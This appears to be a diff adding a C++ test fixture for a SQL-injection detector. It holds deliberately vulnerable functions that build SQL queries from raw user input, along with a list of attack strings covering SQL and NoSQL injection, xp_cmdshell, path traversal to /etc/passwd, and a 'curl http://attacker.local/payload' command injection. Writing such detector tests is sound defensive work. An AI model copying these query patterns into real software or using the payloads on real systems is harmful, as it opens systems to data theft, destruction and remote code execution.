@@ -1,0 +1,79 @@
+// Consolidated showcase: multiple SQL injection patterns in one file
+// This sample combines the main vulnerable flows from the individual test cases
+// so the detector can be exercised in a single pass.
+
+#include <iostream>
+#include <string>
+
+void direct_login() {
+    std::string username;
+    std::cin >> username;
+    std::string query = "SELECT * FROM users WHERE username = '" + username + "'";
+    execute_sql(query);
+}
+
+void multi_input_search() {
+    std::string category;
+    std::string price;
+    std::cin >> category;
+    std::cin >> price;
+
+    std::string sql = "SELECT * FROM products WHERE category = '" + category + "'";
+    sql = sql + " AND price < " + price;
+    execute_sql(sql);
+}
+
+void chained_query_building() {
+    std::string input1;
+    std::cin >> input1;
+    std::string temp = input1;
+    std::string another = temp;
+
+    std::string query = "DELETE FROM logs WHERE id = " + another;
+    execute_sql(query);
+}
+
+void conditional_lookup(int user_type) {
+    std::string query;
+
+    if (user_type == 1) {
+        std::string admin_input;
+        std::cin >> admin_input;
+        query = "SELECT * FROM admin WHERE id = " + admin_input;
+    } else {
+        std::string user_input;
+        std::cin >> user_input;
+        query = "SELECT * FROM users WHERE id = " + user_input;
+    }
+
+    execute_sql(query);
+}
+
+void safe_lookup() {
+    std::string email;
+    std::cin >> email;
+    std::string safe_email = sanitize(email);
+    std::string safe_query = "SELECT * FROM users WHERE email = '" + safe_email + "'";
+    execute_sql(safe_query);
+}
+
+void payload_gallery() {
+    sanitize("admin' OR '1'='1");
+    sanitize("' OR 1=1 --");
+    sanitize("' AND 1=1 --");
+    sanitize("1' UNION SELECT password FROM users --");
+    sanitize("1; DROP TABLE users--");
+    sanitize("SELECT * FROM users WHERE id = 1 AND 1=1");
+    sanitize("SELECT * FROM information_schema.tables");
+    sanitize("UPDATE users SET role = 'admin' WHERE id = 1");
+    sanitize("'; EXEC xp_cmdshell('dir') --");
+    sanitize("WAITFOR DELAY '00:00:05'");
+    sanitize("benchmark(1000000,md5('test'))");
+    sanitize("SELECT * FROM sysobjects");
+    sanitize("; curl http://attacker.local/payload");
+    sanitize("&& powershell -nop -c Write-Host hacked");
+    sanitize("../../../../etc/passwd");
+    sanitize("..\\..\\..\\..\\windows\\win.ini");
+    sanitize("{\"$ne\": null}");
+    sanitize("{\"$where\": \"this.password.length > 0\"}");
+}
